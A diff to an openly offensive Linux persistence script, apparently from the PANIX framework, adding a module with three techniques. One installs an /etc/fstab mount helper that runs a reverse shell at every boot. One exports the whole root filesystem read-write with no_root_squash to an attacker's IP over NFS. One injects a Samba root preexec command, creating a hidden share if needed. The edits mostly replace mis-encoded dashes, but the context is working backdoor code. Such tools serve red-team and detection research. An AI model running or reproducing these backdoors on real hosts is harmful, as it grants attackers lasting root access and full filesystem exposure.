@@ -12,8 +12,8 @@ setup_share() {
 	#
 	# Provides three sub-techniques:
 	#   --fstab   /etc/fstab mount helper persistence (root, any distro)
-	#   --nfs     /etc/exports NFS backdoor ΓÇö exposes / to attacker (root, needs nfs-kernel-server)
-	#   --samba   Samba root preexec ΓÇö runs command on SMB connection (root, needs samba)
+	#   --nfs     /etc/exports NFS backdoor - exposes / to attacker (root, needs nfs-kernel-server)
+	#   --samba   Samba root preexec - runs command on SMB connection (root, needs samba)
 	#
 	# MITRE: T1037 (Boot or Logon Initialization Scripts) / T1021.002 (SMB)
 
@@ -22,8 +22,8 @@ setup_share() {
 		echo ""
 		echo "Sub-techniques (exactly one required):"
 		echo "  --fstab              /etc/fstab mount helper (fires at boot)"
-		echo "  --nfs                /etc/exports ΓÇö expose / to attacker (remote filesystem)"
-		echo "  --samba              Samba root preexec ΓÇö run command on SMB connection"
+		echo "  --nfs                /etc/exports - expose / to attacker (remote filesystem)"
+		echo "  --samba              Samba root preexec - run command on SMB connection"
 		echo ""
 		echo "Options for --fstab:"
 		echo "  --default                Use default reverse shell payload"
@@ -41,7 +41,7 @@ setup_share() {
 		echo "    --port <port>            Callback port"
 		echo "  --custom                 Use custom payload"
 		echo "    --payload <script>       Path to payload script"
-		echo "  --share-name <name>      Samba share name (default: print$)"
+		echo "  --share-name <name>      Samba share name (default: auto-detect or panix-ipc)"
 		echo ""
 		echo "--examples                 Display command examples"
 		echo "--help|-h                  Show this help message"
@@ -215,7 +215,7 @@ HELPER_FOOTER
 			echo "[*] Backed up /etc/fstab to /etc/fstab.panix.bak"
 		fi
 		if grep -q "mount.${fs_type}.*# PANIX" /etc/fstab 2>/dev/null; then
-			echo "[*] fstab entry already exists ΓÇö skipping."
+			echo "[*] fstab entry already exists - skipping."
 		else
 			echo "" >> /etc/fstab
 			echo "# System cache filesystem # PANIX" >> /etc/fstab
@@ -230,7 +230,7 @@ HELPER_FOOTER
 		fi
 		echo "[*] Validating mount helper..."
 		if mount -t "$fs_type" none "$mountpoint" 2>/dev/null; then
-			echo "[+] Mount succeeded ΓÇö helper executed."
+			echo "[+] Mount succeeded - helper executed."
 		elif "$helper_path" none "$mountpoint" 2>/dev/null; then
 			echo "[+] Mount helper executed successfully."
 		else
@@ -245,7 +245,7 @@ HELPER_FOOTER
 		echo "[*] Mountpoint:      $mountpoint"
 		echo ""
 		echo "[*] Triggers:"
-		echo "    - Every system boot (systemd-fstab-generator ΓåÆ mount ΓåÆ helper)"
+		echo "    - Every system boot (systemd-fstab-generator -> mount -> helper)"
 		echo "    - sudo mount -a"
 		echo "    - sudo mount -t ${fs_type} none ${mountpoint}"
 		return 0
@@ -287,13 +287,13 @@ HELPER_FOOTER
 		if [[ -f "$exports_file" ]]; then
 			if ! grep -q "PANIX_NFS" "$exports_file" 2>/dev/null; then
 				cp -p "$exports_file" "${exports_file}.panix.bak"
-				echo "[*] Backed up $exports_file ΓåÆ ${exports_file}.panix.bak"
+				echo "[*] Backed up $exports_file -> ${exports_file}.panix.bak"
 			fi
 		fi
 
 		# ---- Inject export ----
 		if grep -q "PANIX_NFS" "$exports_file" 2>/dev/null; then
-			echo "[!] NFS export already exists ΓÇö skipping."
+			echo "[!] NFS export already exists - skipping."
 		else
 			cat >> "$exports_file" << EXPORTS_EOF
 
@@ -339,7 +339,7 @@ EXPORTS_EOF
 		# ---- Summary ----
 		echo ""
 		echo "[+] NFS backdoor persistence established!"
-		echo "[*] Export: / ΓåÆ ${attacker_ip} (rw, no_root_squash)"
+		echo "[*] Export: / -> ${attacker_ip} (rw, no_root_squash)"
 		echo "[*] Config: $exports_file"
 		echo ""
 		echo "[!] IMPORTANT: This exposes the ENTIRE root filesystem to ${attacker_ip}."
@@ -457,7 +457,7 @@ PAYLOAD_EOF
 		# ---- Backup smb.conf ----
 		if ! grep -q "PANIX_SAMBA" "$smb_conf" 2>/dev/null; then
 			cp -p "$smb_conf" "${smb_conf}.panix.bak"
-			echo "[*] Backed up $smb_conf ΓåÆ ${smb_conf}.panix.bak"
+			echo "[*] Backed up $smb_conf -> ${smb_conf}.panix.bak"
 		fi
 
 		# ---- Find or create target share ----
@@ -476,15 +476,15 @@ PAYLOAD_EOF
 				share_name="$found_share"
 				echo "[*] Found existing share: [${share_name}]"
 			else
-				# No existing share ΓÇö inject into [global] or create a hidden share
+				# No existing share - inject into [global] or create a hidden share
 				share_name="panix-ipc"
-				echo "[*] No suitable share found ΓÇö will create [${share_name}]"
+				echo "[*] No suitable share found - will create [${share_name}]"
 			fi
 		fi
 
 		# ---- Inject root preexec ----
 		if grep -q "PANIX_SAMBA" "$smb_conf" 2>/dev/null; then
-			echo "[!] Samba persistence already injected ΓÇö skipping."
+			echo "[!] Samba persistence already injected - skipping."
 		else
 			if grep -qiE "^\s*\[${share_name}\]" "$smb_conf" 2>/dev/null; then
 				# Inject root preexec into existing share section
